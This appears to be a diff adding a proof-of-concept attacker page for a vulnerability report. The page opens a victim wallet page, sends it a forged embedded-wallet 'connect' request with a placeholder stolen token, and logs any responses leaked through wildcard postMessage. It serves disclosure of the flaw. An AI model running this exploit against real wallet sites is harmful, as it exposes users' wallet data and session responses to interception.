@@ -1,0 +1,69 @@
+<!doctype html>
+<html>
+  <head>
+    <title>Attacker Page — Report 3</title>
+  </head>
+  <body style="font-family: monospace; padding: 20px">
+    <h2>Report 3: Wildcard postMessage Interception</h2>
+    <p>EmbeddedWalletProxy sends data via postMessage(data, "*")</p>
+
+    <input id="victim-url" value="https://poc-privy.vercel.app" style="width: 300px" />
+    <br /><br />
+    <button id="btn-open">Open Victim Page</button>
+    <button id="btn-intercept">Send Wallet Request + Intercept Response</button>
+    <pre id="log"></pre>
+
+    <hr />
+    <p>Other PoCs:
+      <a href="index.html">Report 1</a> |
+      <a href="report4.html">Report 4</a> |
+      <a href="report5.html">Report 5</a>
+    </p>
+
+    <script>
+      var log = document.getElementById("log");
+      function print(msg) {
+        log.textContent += msg + "\n";
+      }
+      var victim = null;
+
+      document.getElementById("btn-open").onclick = function () {
+        var url = document.getElementById("victim-url").value;
+        victim = window.open(url, "victim", "width=700,height=600");
+        print("Opened victim at " + url);
+        print("Listening for wildcard postMessage responses...");
+        print("");
+      };
+
+      window.addEventListener("message", function (e) {
+        print("INTERCEPTED message:");
+        print("  origin: " + e.origin);
+        print("  type:   " + (e.data && e.data.type ? e.data.type : "unknown"));
+        print("  data:   " + JSON.stringify(e.data).substring(0, 200));
+        print("");
+        print("Because postMessage uses '*' as targetOrigin,");
+        print("any window with a reference receives the response.");
+      });
+
+      document.getElementById("btn-intercept").onclick = function () {
+        if (!victim) {
+          print("Open victim first");
+          return;
+        }
+
+        var payload = {
+          type: "PRIVY_EMBEDDED_WALLET_REQUEST",
+          payload: JSON.stringify({
+            id: "attacker-" + Date.now(),
+            event: "connect",
+            data: { accessToken: "stolen-jwt-token-here" },
+          }),
+        };
+
+        victim.postMessage(payload, "*");
+        print("Sent PRIVY_EMBEDDED_WALLET_REQUEST to victim");
+        print("Waiting for wildcard response...");
+      };
+    </script>
+  </body>
+</html>
